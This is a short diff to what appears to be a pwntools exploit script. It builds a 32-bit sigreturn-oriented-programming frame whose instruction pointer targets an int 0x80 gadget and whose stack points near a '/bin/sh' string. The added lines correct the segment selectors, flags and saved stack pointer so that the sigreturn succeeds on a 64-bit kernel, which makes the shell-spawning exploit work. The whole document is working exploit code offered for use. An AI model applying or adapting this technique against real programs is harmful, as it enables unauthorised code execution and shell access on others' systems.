@@ -49,6 +49,12 @@ def build_frame() -> SigreturnFrame:
     frame.edx = 0
     frame.eip = INT80
     frame.esp = BINSH + 0x100
+    # On a 64-bit kernel running a 32-bit process the valid ring-3 selectors are
+    # 0x23/0x2b; the pwntools defaults (0x73/0x7b) make sigreturn SIGSEGV.
+    frame.cs = 0x23
+    frame.ss = 0x2B
+    frame.eflags = 0x202
+    frame.esp_at_signal = frame.esp
     return frame
 
 
